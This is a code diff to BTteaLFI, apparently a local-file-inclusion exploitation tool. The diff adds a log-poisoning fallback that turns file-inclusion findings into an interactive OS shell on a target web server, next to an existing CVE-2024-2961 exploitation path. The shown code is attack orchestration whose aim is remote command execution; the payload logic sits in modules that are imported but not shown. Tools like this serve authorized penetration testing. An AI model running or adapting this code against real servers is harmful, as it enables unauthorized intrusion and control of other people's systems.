@@ -1,5 +1,5 @@
 # BTteaLFI
-# Copyright (C) 2024-2025 BTtea
+# Copyright (C) 2024-2027 BTtea
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
@@ -13,6 +13,8 @@ from lib.os_shell.session_handler import (
 from lib.os_shell.phpinfo_handler import PhpinfoRaceHandler
 from lib.os_shell.filter_handler import PhpFilterHandler
 from lib.os_shell.cve_2024_2961 import Cve2024_2961Handler
+from lib.os_shell.log_poison_handler import (
+    LogPoisonHandler, FILE_INCLUSION_TYPES)
 
 
 # Technique types that MAY support RCE, in priority order.
@@ -49,6 +51,20 @@ def run_os_shell(config, http_client, result):
                 rce_findings.append(f)
 
     if not rce_findings:
+        # Check if we have file-inclusion findings for log poisoning
+        file_incl = [
+            f for f in findings
+            if f.technique_type in FILE_INCLUSION_TYPES
+            or f.technique_type.startswith('path truncation')]
+        if not file_incl:
+            logger.error("No RCE-exploitable LFI payload found.")
+            return
+        logger.info("no direct RCE techniques found, "
+                    "attempting log poisoning for os-shell...")
+        config._fingerprint_banner = getattr(result, 'app_banner', '')
+        config._detected_os = getattr(result, 'os_type', '')
+        if _try_log_poison(config, http_client, file_incl, logger):
+            return
         logger.error("No RCE-exploitable LFI payload found.")
         return
 
@@ -98,12 +114,46 @@ def run_os_shell(config, http_client, result):
                 return
         logger.warning("CVE-2024-2961 exploitation failed")
 
+    # Log poisoning fallback for file-inclusion techniques (AP/RP/ST)
+    file_inclusion_findings = [
+        f for f in findings
+        if f.technique_type in FILE_INCLUSION_TYPES
+        or f.technique_type.startswith('path truncation')]
+    if file_inclusion_findings:
+        logger.info(
+            "attempting log poisoning for os-shell...")
+        config._fingerprint_banner = getattr(result, 'app_banner', '')
+        config._detected_os = getattr(result, 'os_type', '')
+        if _try_log_poison(config, http_client,
+                           file_inclusion_findings, logger):
+            return
+        logger.warning("log poisoning failed")
+
     logger.error("No RCE-exploitable LFI payload found.")
 
 
 # ======================================================================
 # Helpers
 # ======================================================================
+
+def _try_log_poison(config, http_client, file_findings, logger):
+    """Try log poisoning once using the first resolvable finding."""
+    for f in file_findings:
+        parts, inject_idx = _resolve_injection(config, f)
+        if parts is None:
+            continue
+        handler = LogPoisonHandler(
+            config, http_client, f, parts, inject_idx)
+        if handler.setup():
+            logger.info(
+                "os-shell established via log poisoning!",
+                bold=True)
+            _interactive_loop(handler, logger)
+            handler.cleanup()
+            return True
+        return False
+    return False
+
 
 def _resolve_injection(config, finding):
     """Resolve injection parts and index for a finding."""
